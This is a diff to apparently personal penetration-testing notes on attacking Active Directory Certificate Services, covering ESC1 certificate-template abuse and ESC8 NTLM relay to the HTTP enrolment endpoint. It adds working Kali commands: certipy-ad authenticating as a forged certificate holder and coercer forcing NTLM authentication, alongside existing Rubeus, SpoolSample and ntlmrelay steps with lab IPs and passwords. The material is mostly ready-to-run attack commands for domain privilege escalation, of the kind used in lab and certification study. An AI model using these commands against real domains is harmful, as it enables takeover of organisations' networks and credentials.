@@ -14,6 +14,8 @@ If a correct implmentation is given, can improve the security of an organisation
 
 Misconfiguration of the AD CS can lead to domain privilege escalations or persistence.
 
+* [https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf](https://specterops.io/wp-content/uploads/sites/3/2022/06/Certified_Pre-Owned.pdf)
+
 ## Enumerating Certificate Authorities
 
 To find AD CS Certificate Authorities (CA) in domain we can run `certify` with `cas` as parameter.
@@ -25,7 +27,7 @@ To find AD CS Certificate Authorities (CA) in domain we can run `certify` with `
 ```
 We will see in te output the `Root CAs` and the `Enrollment CAs`, in addition to this we will see the certificate chain and the list of certificate templates for each CA, and some information about which principals are allowed to manage them.
 
-## Misconfigured Certificate Templates
+## ESC1 - Misconfigured Certificate Templates
 
 `Certify` also allow us to find vulnerable CAs.
 
@@ -63,9 +65,15 @@ And finally we can use `Rubeus` to request a TGT.
 .\Rubeus asktgt /user:Administrator /certificate:<B64-CERT> /password:certificate-password /enctype:aes256 /nowrap
 ```
 
+Kali alternative:
+
+```
+certipy-ad auth -pfx cert.pfx -dc-ip 192.168.117.60 -password lab -domain corp.com
+```
+
 > **OPSEC Alert**: Use `/enctype:aes256` parameter to use AES256 and avoid RC4.
 
-## NTLM Relaying to ADCS HTTP Endpoints
+## ECS8 - NTLM Relaying to ADCS HTTP Endpoints
 
 Active Directory Certificate Service support HTTP enrolment methods and even inlcudes a GUI. The endpoint is often found in:
 
@@ -83,6 +91,12 @@ Use one of the remote authentication methods to force a connection to our compro
 
 ```powershell
 .\SpoolSample.exe 10.10.10.12 10.10.10.13
+```
+
+Or from kali:
+
+```
+coercer coerce --target-ip 192.168.117.60 --l 192.168.45.242 -u adam -p lab --filter-method-name EfsRpcAddUsersToFile
 ```
 
 On the output of `ntlmrelay` we will see the base64 certificate of the machine account. After obtaining the TGT we can abuse `S4U2self` to obtain a TGS of CIFS service.
